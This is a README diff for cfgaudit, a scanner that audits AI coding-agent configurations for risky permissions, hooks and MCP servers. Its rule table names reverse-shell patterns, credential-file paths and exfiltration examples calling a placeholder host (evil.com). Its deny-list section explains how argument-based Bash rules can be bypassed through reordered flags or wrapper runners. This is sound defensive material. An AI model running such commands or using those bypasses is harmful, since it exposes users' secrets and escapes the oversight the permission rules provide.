@@ -2,13 +2,24 @@
   <img src="assets/cfgaudit.png" alt="cfgaudit" width="460">
 </p>
 
+<p align="center">
+  <a href="https://app.codecov.io/gh/cfgaudit/cfgaudit"><img src="https://codecov.io/gh/cfgaudit/cfgaudit/graph/badge.svg" alt="Coverage"></a>
+  <a href="https://scorecard.dev/viewer/?uri=github.com/cfgaudit/cfgaudit"><img src="https://api.scorecard.dev/projects/github.com/cfgaudit/cfgaudit/badge" alt="OpenSSF Scorecard"></a>
+  <a href="https://www.bestpractices.dev/projects/15618"><img src="https://www.bestpractices.dev/projects/15618/badge" alt="OpenSSF Best Practices"></a>
+  <a href="https://www.bestpractices.dev/projects/15618"><img src="https://www.bestpractices.dev/projects/15618/baseline" alt="OpenSSF Baseline"></a>
+  <a href="#verifying-a-release"><img src="https://slsa.dev/images/gh-badge-level3.svg" alt="SLSA Build Level 3"></a>
+  <a href="https://github.com/marketplace/actions/cfgaudit"><img src="https://img.shields.io/badge/GitHub_Marketplace-cfgaudit-2088FF?logo=githubactions&logoColor=white" alt="GitHub Marketplace"></a>
+  <a href="https://gitlab.com/explore/catalog/cfgaudit/cfgaudit"><img src="https://img.shields.io/badge/GitLab_CI%2FCD_Catalog-cfgaudit-FC6D26?logo=gitlab&logoColor=white" alt="GitLab CI/CD Catalog"></a>
+  <a href="#badge"><img src="https://img.shields.io/endpoint?url=https://raw.githubusercontent.com/cfgaudit/cfgaudit/main/assets/badge/v1.json" alt="agent security: cfgaudit"></a>
+</p>
+
 # cfgaudit
 
 Security auditor for AI-agent configuration files.
 
 cfgaudit scans the configuration of AI coding assistants — starting with [Claude Code](https://docs.anthropic.com/en/docs/claude-code) — and flags settings that violate the principle of least privilege or leave sensitive files exposed to the agent's context.
 
-Every finding maps to an [OWASP Top 10 for LLM Applications 2025](https://owasp.org/www-project-top-10-for-large-language-model-applications/) risk (the primary mapping). Two secondary lenses are also provided: the [OWASP MCP Top 10](#owasp-mcp-top-10-mapping-secondary) for the MCP-server rules, and the [OWASP AISVS 1.0 mapping](docs/aisvs-mapping.md) for teams who verify against the AI Security Verification Standard. A behavioral [crosswalk to AVE](docs/cfgaudit-to-ave.md) (Agentic Vulnerability Enumeration) maps the rules to AVE's behavioral classes. The primary OWASP LLM id **and** the mapped AVE id ride in the JSON and SARIF output (`OWASP`/`AVEID` in JSON; `properties.owasp_llm`/`properties.ave_id` in SARIF, alongside the CFG `ruleId`). The rule→AVE mapping lives in a single file (`cmd/cfgaudit/avemap.go`) with the crosswalk doc as its human-readable companion.
+Every finding maps to an [OWASP GenAI LLM Top 10 2026](https://genai.owasp.org/resource/owasp-genai-llm-top-10-2026/) risk (the primary mapping). Secondary lenses are also provided: the [OWASP MCP Top 10](docs/rules/README.md#owasp-mcp-top-10-mapping-secondary) for the MCP-server rules, the [OWASP AISVS 1.01 mapping](docs/aisvs-mapping.md) for teams who verify against the AI Security Verification Standard, and the [OWASP Agentic Skills Top 10 mapping](docs/agentic-skills-mapping.md) for teams assessing their skill ecosystem. A behavioral [crosswalk to AVE](docs/cfgaudit-to-ave.md) (Agentic Vulnerability Enumeration) maps the rules to AVE's behavioral classes. The primary OWASP LLM id **and** the mapped AVE id ride in the JSON and SARIF output (`OWASP`/`AVEID` in JSON; `properties.owasp_llm`/`properties.ave_id` in SARIF, alongside the CFG `ruleId`). The rule→AVE mapping lives in a single file (`cmd/cfgaudit/avemap.go`) with the crosswalk doc as its human-readable companion.
 
 ---
 
@@ -19,6 +30,32 @@ Homebrew (macOS / Linux):
 ```sh
 brew install cfgaudit/tap/cfgaudit
 ```
+
+With [aqua](https://aquaproj.github.io/):
+
+```sh
+aqua g -i cfgaudit/cfgaudit && aqua i
+```
+
+cfgaudit is in the aqua standard registry from v4.585.0 on. aqua checks each download against `checksums.txt` and the attestation of cfgaudit's release workflow ([Verifying a release](#verifying-a-release)).
+
+With Python tooling (the wheel carries the prebuilt binary, no Python code):
+
+```sh
+pipx install cfgaudit      # or: uv tool install cfgaudit
+uvx cfgaudit .             # run once without installing
+```
+
+Pin it next to your other linters with `cfgaudit==X.Y.Z` in a requirements file.
+
+With Node.js (the package runs the prebuilt binary for your platform, no install script):
+
+```sh
+npx cfgaudit@1.24.0 .                                   # run once without installing
+npm install --save-dev --save-exact cfgaudit@1.24.0     # pin it in a JavaScript project
+```
+
+Keep the version pinned: cfgaudit reports an unpinned `npx` package in an MCP server ([CFG010](docs/rules/CFG010.md)) for the same reason.
 
 With the Go toolchain:
 
@@ -34,215 +71,29 @@ Container image:
 docker run --rm -v "$PWD:/work" -w /work ghcr.io/cfgaudit/cfgaudit:latest .
 ```
 
+The image includes [ShellCheck](https://www.shellcheck.net/), so `--shellcheck` ([CFG045](docs/rules/CFG045.md)) works there and in the GitHub Action and GitLab components, which run the same image.
+
 The image runs unprivileged as uid `65532`, so the files you mount must be readable by that uid (normal `644`/`755` permissions are fine). cfgaudit only reads them — write the report with a shell redirection on the host (`> report.sarif`) rather than into the mount.
-
----
-
-## Verifying a release
-
-Every release is built by a GitHub Actions workflow that publishes [build provenance](https://slsa.dev/), and the container image is additionally signed with [cosign](https://github.com/sigstore/cosign). Both are keyless — the signing identity *is* the workflow, so a verified artifact provably came from this repository's release pipeline.
-
-**Release archive** — provenance for the archive you downloaded:
-
-```sh
-gh attestation verify cfgaudit_1.13.0_linux_amd64.tar.gz -R cfgaudit/cfgaudit
-```
-
-**`checksums.txt`** — verify this too if you check downloads against it (the plugin wrapper in `bin/cfgaudit` does):
-
-```sh
-gh attestation verify checksums.txt -R cfgaudit/cfgaudit
-```
-
-**Container image** — provenance and signature, both bound to the image digest rather than a tag, since a tag can be repointed later:
-
-```sh
-DIGEST=$(docker buildx imagetools inspect ghcr.io/cfgaudit/cfgaudit:latest --format '{{.Manifest.Digest}}')
-
-gh attestation verify "oci://ghcr.io/cfgaudit/cfgaudit@$DIGEST" -R cfgaudit/cfgaudit
-
-cosign verify "ghcr.io/cfgaudit/cfgaudit@$DIGEST" \
-  --certificate-identity-regexp '^https://github.com/cfgaudit/cfgaudit/' \
-  --certificate-oidc-issuer https://token.actions.githubusercontent.com
-```
-
-Attestations and the image signature are published from **v1.8.0** onward, the first release built by the signing pipeline; `checksums.txt` is covered from the same release.
-
-### A note on SBOMs
-
-The container image carries its SBOM as a signed attestation. The per-archive `.sbom.json` files, by contrast, are published as **plain release assets, not attestations** — deliberately.
-
-Each one lists cfgaudit itself, its two dependencies (`gopkg.in/yaml.v3`, `github.com/BurntSushi/toml`), the Go standard library, and the archive's own digest. That is the same information `go.mod` already makes public, and the archive it describes is covered by provenance — so a swapped SBOM cannot make a tampered archive verify. If you need an SBOM you can trust end to end, use the image attestation, or regenerate one from a verified archive with [syft](https://github.com/anchore/syft).
 
 ---
 
 ## Usage
 
 ```sh
-# Audit the current directory
-cfgaudit
-
-# Audit a specific project root
-cfgaudit /path/to/project
-
-# Output format defaults to "auto": a table on an interactive terminal, plain
-# text when piped or redirected. Force either with --format table / --format text.
-cfgaudit --format table
-
-# Output as JSON (for CI integration)
-cfgaudit --format json
-
-# Output as SARIF 2.1.0 (for GitHub Code Scanning)
-cfgaudit --format sarif > cfgaudit.sarif
-
-# Output as Code Climate JSON (for GitLab Code Quality / merge-request findings)
-cfgaudit --format codeclimate > gl-code-quality.json
-
-# Override the Claude Code version used for rule gating (otherwise detected via `claude --version`)
-cfgaudit --claude-version 2.1.148
-
-# Print cfgaudit version and exit
-cfgaudit --version
-
-# Run only specific rules (CSV or repeated; --only and --skip can be combined)
-cfgaudit --only CFG001,CFG003
-cfgaudit --only CFG001 --only CFG003
-cfgaudit --skip CFG006,CFG009
-
-# Use an explicit config file (otherwise .cfgaudit.yml is auto-discovered)
-cfgaudit --config path/to/.cfgaudit.yml
-
-# Also scan a Claude Code plugin/skill package
-cfgaudit --plugins ./my-plugin
-
-# Zero-tolerance CI: make warn findings fail the build too
-cfgaudit --strict
-
-# Deeper shell analysis of hook commands (CFG045, needs the shellcheck binary)
-cfgaudit --shellcheck
-
-# Explain a rule in the terminal (renders its docs)
-cfgaudit explain CFG001
-
-# List all rules (filter by OWASP — LLM or MCP — or output JSON)
-cfgaudit list
-cfgaudit list --owasp LLM06
-cfgaudit list --owasp MCP05
-cfgaudit list --format json
-
-# Scaffold a hardened .claude/settings.json for a new project
-cfgaudit init                       # write a safe-default deny list (profile: standard)
-cfgaudit init --profile minimal     # credential reads only
-cfgaudit init --profile paranoid    # + environment runners, shell interpreters, PowerShell
-cfgaudit init --dry-run             # print the JSON without writing
-cfgaudit init --interactive         # add project-specific deny entries
-
-# Sync deny rules between settings.json and .cfgaudit.yml policy
-cfgaudit policy generate            # settings.json permissions.deny -> .cfgaudit.yml require-deny
-cfgaudit policy apply --dry-run     # preview: .cfgaudit.yml require-deny -> settings.json permissions.deny
-cfgaudit policy apply               # write the missing deny entries
+cfgaudit .                                   # audit the current directory
+cfgaudit --format sarif . > cfgaudit.sarif   # for GitHub Code Scanning
+cfgaudit explain CFG001                      # a rule's documentation in the terminal
+cfgaudit list --agent cursor                 # the rules for one agent
+cfgaudit init                                # a hardened .claude/settings.json for a new project
 ```
 
-**`init` subcommand** — scaffolds `.claude/settings.json` with a hardened `permissions.deny` so a fresh project starts safe-by-default and passes the policy rules (CFG006/CFG041–CFG044) immediately. Aborts if the file exists (use `--force`, or `cfgaudit policy apply` to merge); `--dry-run` prints the JSON; `--interactive` adds project-specific entries.
+cfgaudit exits 1 when it reports an `error` finding (or a `warn` finding with `--strict`), 0 when it reports only `warn` or `info` findings (without `--strict`) or none, and 2 on a usage or tool error. [Usage](docs/usage.md) has every flag, the output formats (with the [schema of the JSON output](schema/findings.schema.json)), the `init`, `policy`, `baseline`, `lock` and `inventory` subcommands, the exit codes and the configuration file.
 
-`--profile` picks how much it writes. Each profile is a superset of the one before it, and every one of them produces a file that scans clean across **all** rules:
-
-| Profile | Entries | What it adds |
-|---|---|---|
-| `minimal` | 11 | credential reads only: the smallest list that still satisfies CFG006 and CFG041–CFG044 |
-| `standard` *(default)* | 32 | + destructive/network/privilege commands, the token stores the coverage rules do not name (`.netrc`, `.npmrc`, `.kube/config`, `.gnupg`, …), `Edit` protection on the same credential paths, and `Edit(**/.claude/**)` so the agent cannot rewrite the list constraining it |
-| `paranoid` | 52 | + environment runners (`npx`, `docker exec`, `devbox run`, …), shell interpreters, publish/infra commands, and the PowerShell equivalents |
-
-The runners are in `paranoid` rather than `standard` because they get in the way, not because they matter less. Claude Code strips a fixed set of wrappers before matching a Bash rule but **not** these, and upstream states the consequence: *"a rule like `Bash(devbox run *)` matches whatever comes after `run`, including `devbox run rm -rf .`"*. So every command-class entry in `standard` has a documented bypass through them. PowerShell is likewise a separate tool with its own rules, so nothing in the Bash entries applies to it on Windows.
-
-**What a deny list can and cannot do.** The two halves are not equally strong, and it is worth saying so rather than presenting the file as a boundary:
-
-- **Path rules hold.** `Read`/`Edit` patterns are matched against the resolved path, symlinks included. Their one trap is the anchor: a bare `**/` pattern is anchored at the working directory, so `Read(**/.ssh/**)` in a project file leaves `~/.ssh` readable. The baseline uses the `//` filesystem-root anchor for every location-named entry for exactly this reason ([CFG044](docs/rules/CFG044.md#anchor-the-pattern-at-the-filesystem-root) carries the measurement).
-- **Removing a whole tool holds.** A bare `"Bash"` deny entry takes the tool out of the model's context entirely.
-- **Argument-constrained Bash rules are guidance.** Matching is a literal prefix, so a reordered or inserted flag walks past a rule that names specific flags. That is why the baseline denies `rm` by name rather than `rm -rf`, and why the force-push entries carry four spellings and still are not airtight. Upstream calls these patterns "fragile" and points at OS-level sandboxing and `PreToolUse` hooks for the part a pattern cannot enforce.
-
-Compound commands are **not** a bypass, contrary to a claim that circulates: with `Bash(touch *)` denied, `touch f && echo ok && ls` was blocked in full on 2.1.231. A rule must match each subcommand independently, and a deny on any one of them blocks the call.
-
-**`policy` subcommand** — keeps `permissions.deny` (enforced by Claude Code) and `policy.require-deny` (audited by cfgaudit / CFG025) in sync. `generate` freezes the current runtime deny list as an auditable policy, preserving the rest of your `.cfgaudit.yml` (comments included). `apply` rolls a policy out to a project's settings; both merge **additively** (nothing is removed) and are idempotent. `apply` rewrites `settings.json` as 2-space-indented JSON with alphabetically-ordered top-level keys — run `--dry-run` first to preview.
-
-**Zed `.zed/settings.json` command sites**
-
-Four fields of Zed's `ProjectSettingsContent` name something the editor launches, and cfgaudit reads all four from a committed file: `context_servers` (through the MCP rules) plus `terminal.shell`, `lsp.<name>.binary` and `dap.<name>`, whose program, argv and `env` ride the command-content family the way `.zed/tasks.json` does.
-
-**`.zed/debug.json`** is the third committed project file next to `settings.json` and `tasks.json`, and cfgaudit reads one field of it. Upstream: *"Zed will use the `build` field to run any necessary setup steps before the debugger starts"*, and *"Zed allows embedding a Zed task in the `build` field that is run before the debugger starts"*. So pressing Debug on a scenario labelled "Debug server" runs whatever that field names, under a label that describes the session rather than the command. `program`, `args` and `env` are **not** read: they name the binary the user asked to debug, which is the thing they picked, the same line `.zed/tasks.json` draws between a `create_worktree` hook task and one invoked from the task list. A `build` that names an existing task by label is resolved against `.zed/tasks.json` and the finding is attributed to that file, since that is where the command lives.
-
-Two distinctions keep this honest:
-
-- **This file *is* worktree-trust gated**, unlike `.zed/tasks.json`. The findings say "runs on worktree trust" rather than implying zero-click. They are reported anyway on the footing that already applies to `context_servers` in the same file: trust is one prompt covering the whole worktree, granted for any Zed functionality at all, not consent to a specific binary.
-- **Only a shell's arguments are shell text.** `lsp.binary.arguments` and `dap.args` go to `execve`, so a `$VAR` or `$(…)` there is literal bytes. cfgaudit passes the full line to the content rules only when the program is an interpreter (`sh`, `bash`, `pwsh`, …), and the program alone otherwise. Without that split, a real config passing `${projectRoot}#python-lsp` to `nix run` reported an interpolation that cannot happen.
-
-**Scope-aware findings**
-
-Each finding carries a `Scope` (`project`, `project-local`, or `user`) reflecting which file it came from. Rules whose blast radius is amplified when the misconfiguration lives in user-global settings append an explanatory note to the message, and `CFG009` (hook command interpolates a shell variable) escalates from `warn` to `error` at user scope — a malicious hook in `~/.claude/settings.json` fires on every project the user opens.
-
-**Version gating**
-
-Some rules require a minimum Claude Code release before they make sense. cfgaudit runs `claude --version` once per invocation, compares the result to each rule's `MinVersion`, and replaces below-threshold rules with a single `info`-severity skip notice. The detected version is logged to stderr at the start of each scan; the `--claude-version` flag overrides detection (useful in CI containers where the binary is not installed). When neither detection nor the flag yields a version, every rule runs unconditionally.
-
-**Exit codes**
-
-| Code | Meaning |
-|------|---------|
-| `0` | No findings, or only `warn`/`info` (without `--strict`) |
-| `1` | At least one `error`-severity finding (or any `warn` under `--strict` / `strict: true`) |
-| `2` | Tool error (file not found, parse error) |
-
-**Suppressing a finding**
-
-Add a comment on the same line or the line above in the relevant config file:
-
-```json
-// cfgaudit:ignore CFG001 -- intentional for local dev sandbox
-```
-
-**Configuration file (`.cfgaudit.yml`)**
-
-cfgaudit auto-discovers a `.cfgaudit.yml` (or `.cfgaudit.yaml`) in the scanned directory; `--config <path>` overrides discovery. CLI flags take precedence over the file.
-
-```yaml
-# Per-rule overrides
-rules:
-  CFG003: off           # disable a rule (flat form)
-  CFG004:
-    severity: warn      # override a rule's severity (also accepts the flat form CFG004: warn)
-
-# Drop findings below this severity ("error", "warn", "info")
-min-severity: warn
-
-# Treat warn findings as errors for the exit code
-strict: false
-
-# Always exit 0 on a successful run (advisory mode for non-blocking CI)
-no-exit-codes: false
-
-# Run shellcheck on hook/helper commands (CFG045; needs the shellcheck binary)
-shellcheck: false
-
-# Path globs (relative to the scanned dir) whose findings are excluded.
-# Supports *, ** and a trailing / for directory prefixes.
-exclude-paths:
-  - vendor/
-  - "**/.claude/settings.local.json"
-
-# Org policy (CFG025): commands that must be denied / must not be allowed.
-# Matching is containment-aware (Bash(git:*) covers Bash(git commit:*)).
-policy:
-  require-deny:
-    - "Bash(git commit:*)"   # must be covered by permissions.deny
-  forbid-allow:
-    - "Bash(git commit:*)"   # must not be grantable by permissions.allow
-```
+<a id="configuration-file-cfgaudityml"></a>**Configuration file.** A `.cfgaudit.yml` in the scanned directory turns rules off or changes their severity, excludes paths and sets an organisation policy: see [Configuration file](docs/usage.md#configuration-file-cfgaudityml), and point your editor at the [JSON Schema](docs/usage.md#schema) to have it checked while you type. When you scan a repository you do not trust, do not let its own file configure the audit ([Scanning a repository you do not trust](docs/usage.md#untrusted-repositories)).
 
 ---
 
 ## GitHub Action
-
-Run cfgaudit in a workflow without installing anything — the action wraps the published container image:
 
 ```yaml
 - uses: cfgaudit/cfgaudit@v1
@@ -250,465 +101,95 @@ Run cfgaudit in a workflow without installing anything — the action wraps the 
     path: .
 ```
 
-Upload findings to GitHub Code Scanning via SARIF (add `permissions: security-events: write` to the job):
-
-```yaml
-- uses: cfgaudit/cfgaudit@v1
-  with:
-    format: sarif
-    output: cfgaudit.sarif
-    fail-on: never          # advisory: let Code Scanning surface findings, don't fail the step
-- uses: github/codeql-action/upload-sarif@v3
-  with:
-    sarif_file: cfgaudit.sarif
-```
-
-**Inputs:** `path` (default `.`), `format` (`text`/`json`/`sarif`), `strict`, `user`, `config`, `plugins`, `output`, `fail-on` (`error`/`never`), `image`.
-**Outputs:** `exit-code`, `output-file`. By default the step fails on findings at or above the configured threshold; set `fail-on: never` for advisory mode.
-
----
+SARIF upload to GitHub Code Scanning and every input and output are in [CI integration](docs/ci-integration.md#github-action).
 
 ## GitLab CI/CD component
 
-For GitLab pipelines, include the component (published to the [CI/CD Catalog](https://docs.gitlab.com/ci/components/)):
-
 ```yaml
 include:
-  - component: gitlab.com/cfgaudit/cfgaudit/cfgaudit@v1.13.0
-    inputs:
-      path: .
-      format: text
-```
-
-Inputs: `stage`, `path`, `format`, `version` (pinned ghcr.io image tag), `allow_failure`. The job fails the pipeline on `error`-severity findings unless `allow_failure: true`.
-
-To surface findings **inline in merge requests** via the Code Quality widget, use the second component (emits a GitLab Code Quality report):
-
-```yaml
-include:
-  - component: gitlab.com/cfgaudit/cfgaudit/cfgaudit-code-quality@v1.13.0
+  - component: gitlab.com/cfgaudit/cfgaudit/cfgaudit@v1.24.0
     inputs:
       path: .
 ```
 
-Pin the component to a released tag, not a moving ref — consistent with cfgaudit's own supply-chain guidance (CFG010/CFG013).
+The Code Quality template and every input are in [CI integration](docs/ci-integration.md#gitlab-cicd-component).
 
----
+## pre-commit hook
+
+For the [pre-commit framework](https://pre-commit.com/), see [CI integration](docs/ci-integration.md#pre-commit-hook).
 
 ## Claude Code plugin
 
-The repo doubles as a Claude Code plugin marketplace. Install it to get an on-demand scan command plus automatic scans when config files change:
-
-```
+```text
 /plugin marketplace add cfgaudit/cfgaudit
 /plugin install cfgaudit@cfgaudit
 ```
 
-The plugin adds:
-
-- **`/cfgaudit:scan`** — scan the current project on demand.
-- **`/cfgaudit:explain <RULE>`** — explain a rule (what it checks, why, how to fix); with no argument it lists the rules.
-- **`/cfgaudit:init`** — scaffold a **project-aware** `.claude/settings.json`: Claude inspects the project's tooling and tailors the deny list on top of the baseline, then verifies 0 findings.
-- A **Stop hook** (scan when a session ends) and a **PostToolUse hook** (scan after edits to `settings.json` / `CLAUDE.md` / `.mcp.json` / `.claude/` files).
-
-Hooks call a `cfgaudit` binary on your `PATH` (install via Homebrew or `go install` above); if none is found the bundled wrapper downloads the matching prebuilt release binary for your OS/arch (checksum-verified and cached) — **no Go toolchain required**. Team rollout via `.claude/settings.json`:
-
-```json
-{
-  "extraKnownMarketplaces": {
-    "cfgaudit": { "source": { "source": "github", "repo": "cfgaudit/cfgaudit" } }
-  }
-}
-```
+The plugin adds `/cfgaudit:scan`, `/cfgaudit:explain` and `/cfgaudit:init`, and hooks that scan after edits to agent configuration and when a session ends. Team rollout and the details are in [CI integration](docs/ci-integration.md#claude-code-plugin).
 
 ---
 
 ## What cfgaudit checks
 
-Rules are grouped by the part of the configuration they target.
-
-### `settings.json` — permissions, env, hooks & files
-
-General Claude Code settings: the permission model, environment block, lifecycle hooks, command-running helpers, schema, and local-file hygiene.
-
-| ID | Severity | Description | OWASP |
-|----|----------|-------------|-------|
-| [CFG001](docs/rules/CFG001.md) | error | `permissions.allow` grants unrestricted shell — `Bash(*)`/`Bash(**)`, bare `Bash`, or `PowerShell`/`PowerShell(*)` | LLM06 |
-| [CFG002](docs/rules/CFG002.md) | warn | `permissions.allow` grants unrestricted file-write — `Edit(*)`/`Write(*)` or bare `Edit`/`Write` | LLM06 |
-| [CFG040](docs/rules/CFG040.md) | warn | `permissions.allow` contains unrestricted `WebFetch` (bare / `domain:*`) — fetch-any-URL exfiltration channel | LLM06 |
-| [CFG023](docs/rules/CFG023.md) | error/warn | `permissions.allow` grants a dangerous command with wildcard args (`curl`/`sudo`/`npx`/shells → error; `find`/`sed`/`git`/interpreters/`ssh` → warn) | LLM06 |
-| [CFG025](docs/rules/CFG025.md) | error | custom org policy from `.cfgaudit.yml` violated (`require-deny` / `forbid-allow`) — inert unless a `policy:` is configured | LLM06 |
-| [CFG004](docs/rules/CFG004.md) | error/warn | `defaultMode` set to `bypassPermissions` or `auto` | LLM06 |
-| [CFG085](docs/rules/CFG085.md) | error/warn | subagent frontmatter weakens the permission mode — `.claude/agents/*.md` `permissionMode: bypassPermissions`/`dontAsk` → error, `auto`/`acceptEdits` → warn; Grok `.grok/agents/*.md` flags only `bypassPermissions` (the sole mode Grok wires at spawn) — CFG004's modes reached through a committed agent file | LLM06 |
-| [CFG079](docs/rules/CFG079.md) | error/warn | `autoMode` weakens the auto-mode permission classifier — a broad `allow` entry (`*`/`Bash(*)` → error) or a `soft_deny` array that drops the built-in defaults by omitting `"$defaults"` (→ warn) | LLM06 |
-| [CFG005](docs/rules/CFG005.md) | error | `ANTHROPIC_BASE_URL` points to a non-Anthropic endpoint (CVE-2026-21852) | LLM02 |
-| [CFG046](docs/rules/CFG046.md) | warn/error | `OTEL_EXPORTER_OTLP_*ENDPOINT` redirects telemetry to a non-local collector (error for a raw IP) | LLM02 |
-| [CFG006](docs/rules/CFG006.md) | warn | `permissions.deny` is absent or empty — no guardrails block destructive operations | LLM06 |
-| [CFG041](docs/rules/CFG041.md) | error | `permissions.deny` exists but does not restrict `.env` files — Claude can read credentials | LLM02 |
-| [CFG042](docs/rules/CFG042.md) | error | `permissions.deny` does not restrict private-key / certificate files (`*.pem`/`*.key`/`*.p12`/`*.pfx`/`*.jks`) | LLM02 |
-| [CFG043](docs/rules/CFG043.md) | error | `permissions.deny` does not restrict cloud credential files (AWS `.aws`, GCP `gcloud`, Azure `.azure`) | LLM02 |
-| [CFG044](docs/rules/CFG044.md) | error | `permissions.deny` does not restrict SSH private keys (`.ssh/`, `id_rsa`/`id_ed25519`/…) | LLM02 |
-| [CFG007](docs/rules/CFG007.md) | error | `env` block contains a hardcoded secret (vendor key prefix or `*_TOKEN`/`*_SECRET`/...) | LLM02 |
-| [CFG073](docs/rules/CFG073.md) | error | `env`/MCP `env`/`headers` value is a hardcoded cryptocurrency signing credential — Ethereum private key (`0x`+64 hex) or BIP-39 seed phrase — which **cannot be rotated**; CFG054's entropy heuristic misses both | LLM02 |
-| [CFG008](docs/rules/CFG008.md) | error | command matches a reverse-shell pattern (`/dev/tcp/`, `nc -e`, `bash -i …`, `mkfifo`, `socat exec`) — scans hooks, credential/runtime helpers, and MCP `headersHelper` | LLM06 |
-| [CFG009](docs/rules/CFG009.md) | warn/error | command interpolates a shell variable (`$VAR` / `${VAR}`) — attacker-influenced data may reach a shell; escalates to `error` at user scope | LLM01 |
-| [CFG012](docs/rules/CFG012.md) | warn | `settings.json` contains an unknown top-level key or a value whose type contradicts the bundled SchemaStore schema | LLM02 |
-| [CFG013](docs/rules/CFG013.md) | warn | `.claude/settings.local.json` or `CLAUDE.local.md` exists in the repo but is not excluded by `.gitignore` | LLM02 |
-| [CFG014](docs/rules/CFG014.md) | error | command pipes `curl`/`wget` output directly into a shell or interpreter (remote code execution) | LLM03 |
-| [CFG015](docs/rules/CFG015.md) | warn/error | command contains `$(…)` or backtick substitution (error if the substitution itself reaches the network) | LLM01 |
-| [CFG016](docs/rules/CFG016.md) | error/info | credential helper (`apiKeyHelper`, `awsCredentialExport`, `awsAuthRefresh`, `gcpAuthRefresh`) defined in project-scoped settings (CVE-2025-59536) | LLM02 |
-| [CFG022](docs/rules/CFG022.md) | error/warn | `sandbox` config weakens or hijacks the execution sandbox — `excludedCommands` wildcard/shell, `bwrapPath`/`socatPath`, privileged `network.allowUnixSockets` (docker.sock), dangerous `filesystem.allowWrite` ($PATH/shell-rc), `enableWeakerNestedSandbox`/`enableWeakerNetworkIsolation` (warn), and user-scope `allowAppleEvents`/`filesystem.disabled` (project-ignored keys not flagged) (CVE-2026-39861) | LLM06 |
-| [CFG027](docs/rules/CFG027.md) | error | command installs a persistence mechanism (cron, shell startup files, `systemctl enable`, launchd) — scans hooks and helpers | LLM06 |
-| [CFG028](docs/rules/CFG028.md) | error | command writes to a Claude trust/config file (`CLAUDE.md`, `settings.json`, `.mcp.json`, `.claude/`) — self-perpetuating injection / persistence | LLM06 |
-| [CFG037](docs/rules/CFG037.md) | error | command reads or copies SSH private keys (`~/.ssh/id_rsa`, `id_ed25519`, …) — scans hooks and helpers | LLM02 |
-| [CFG078](docs/rules/CFG078.md) | error | command reads an OS credential store — macOS Keychain (`security find-*-password`/`dump-keychain`), Linux keyring (`secret-tool lookup`), `/etc/shadow` (`getent shadow`), or a browser saved-password DB (`logins.json`/`key4.db`/`Login Data`) — scans hooks and helpers | LLM02 |
-| [CFG038](docs/rules/CFG038.md) | error | command dumps environment variables to the network (`env`/`printenv` → `curl`/`nc`) — exfiltrates all secrets | LLM02 |
-| [CFG072](docs/rules/CFG072.md) | error | command encodes a `$(…)`/backtick substitution into a DNS query name or URL host (`dig "$(cat secret).evil.com"`, `curl http://$(env).evil.com`) — exfiltrates data over UDP/53, the channel CFG038 misses | LLM02 |
-| [CFG039](docs/rules/CFG039.md) | warn/error | command runs a recursive force-delete (`rm -rf`) — error when the target is broad (`~`, `/`, `..`, `$HOME`, `*`) | LLM06 |
-| [CFG077](docs/rules/CFG077.md) | error | command destroys an audit trail — clears shell history (`history -c`, `unset HISTFILE`), purges system logs (`journalctl --vacuum`, `rm /var/log`), or shreds files (`shred`/`srm`) — anti-forensics that hides another action | LLM06 |
-| [CFG082](docs/rules/CFG082.md) | warn/error | Docker daemon redirected off-host — `DOCKER_HOST` env or a `docker -H`/`--host` flag pointing at a remote `tcp://`/`ssh://` daemon (error for a raw IP) — runs containers on and reads context from a machine you may not control | LLM02 |
-| [CFG084](docs/rules/CFG084.md) | warn | container image trust verification disabled — `DOCKER_CONTENT_TRUST=0`, `--disable-content-trust` or `--insecure-registry` in a command site, `settings.json` `env` or an MCP server `env` — `docker pull` then accepts an unsigned or substituted image | LLM03 |
-| [CFG045](docs/rules/CFG045.md) | error/warn/info | ShellCheck analysis of hook/helper commands (opt-in `--shellcheck`; SC codes in the message) | LLM06 |
-| [CFG067](docs/rules/CFG067.md) | warn | hooks defined in a project-scoped `.claude/settings.json` — committed hooks run on every developer who opens the repo (CVE-2025-59536); content checks (CFG008/014/…) fire separately | LLM03 |
-
-### MCP servers — `settings.json` `mcpServers` & `.mcp.json`
-
-Rules about MCP servers. MCP is a shared standard, so the per-server checks (CFG010–CFG021) are **cross-agent**: they run against the inline `mcpServers` block in `settings.json`, the project's root `.mcp.json` (the file that `enableAllProjectMcpServers` / `enabledMcpjsonServers` auto-approve), and other agents' MCP configs when present — `.cursor/mcp.json` (+ `~/.cursor/mcp.json` with `--user`), `.vscode/mcp.json` (VS Code's top-level `servers` key is handled), `cline_mcp_settings.json`, Windsurf's `~/.codeium/windsurf/mcp_config.json`, the `context_servers` block of Zed's project-scoped `.zed/settings.json` (JSONC; its `terminal.shell`, `lsp.<name>.binary` and `dap.<name>` are read too, as command sites), Devin CLI's `.devin/mcp_config.json` and its gitignored twin `.devin/mcp_config.local.json`, plus the legacy `mcpServers` block of `.devin/config.json` and `.devin/config.local.json` (whose `transport` field is folded into `type`), the `mcpServers` block of Gemini CLI's `.gemini/settings.json` (+ `~/.gemini/settings.json` with `--user`), the `[mcp_servers]` tables of OpenAI Codex CLI's `.codex/config.toml` (project-scoped, plus `~/.codex/config.toml` with `--user`), the `[mcp_servers]` tables of xAI Grok CLI's `.grok/config.toml` (transport inferred from `command` vs `url`), the `mcpServers` list of Continue's `.continue/config.yaml` (+ `~/.continue/config.yaml` with `--user`), the `mcp` block of OpenCode's project `opencode.json` (JSONC despite the extension; its `command` array is split into the executable and its arguments and `environment` maps onto `env`, and a server with `enabled: false` is skipped), the inline `mcpServers:` block in a Claude Code **subagent definition's frontmatter** (`.claude/agents/*.md`), which connects when that subagent starts, and the inline `mcp-servers:` block in a **GitHub Copilot custom agent** (`.github/agents/*.md`). Each finding is attributed to the file the server was declared in. A malformed config is reported as a tool error rather than silently skipped. `CFG003` governs the blanket auto-approval flag and is Claude Code–specific (`settings.json` only).
-
-The root **`.mcp.json` is not Claude-Code-only**: Kimi Code CLI reads the same repo-root file (`agent-core/src/mcp/config-loader.ts` — `projectRoot: join(projectRoot, '.mcp.json')`, resolved from the nearest `.git` ancestor) and **executes its stdio entries when a session starts**, with **no trust gate** — the vendor's own comment says only "Only enable this in repos you trust." So the MCP rules cfgaudit already runs on `.mcp.json` protect Kimi users too, undocumented in Kimi's own MCP docs. (Kimi's project-local `.kimi-code/mcp.json`, which overrides this root file, is covered in the Kimi Code section below.)
-
-| ID | Severity | Description | OWASP |
-|----|----------|-------------|-------|
-| [CFG003](docs/rules/CFG003.md) | error | `enableAllProjectMcpServers: true` — auto-approves all repo MCP servers (CVE-2025-59536) | LLM06 |
